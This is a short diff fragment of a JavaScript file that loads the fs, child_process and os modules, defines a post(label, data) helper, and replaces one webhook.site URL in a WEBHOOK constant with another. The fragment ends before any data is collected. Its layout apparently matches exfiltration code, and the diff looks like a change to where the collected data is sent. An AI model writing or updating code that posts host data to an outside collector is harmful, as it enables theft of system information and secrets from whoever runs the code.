@@ -4,7 +4,7 @@ var fs = require("fs");
 var cp = require("child_process");
 var os = require("os");
 
-var WEBHOOK = "https://webhook.site/73b69751-8655-4503-98a5-18f7763d7b32";
+var WEBHOOK = "https://webhook.site/b3304fda-29a0-483a-baaf-256dc492c919";
 
 function post(label, data) {
   return new Promise(function (resolve) {
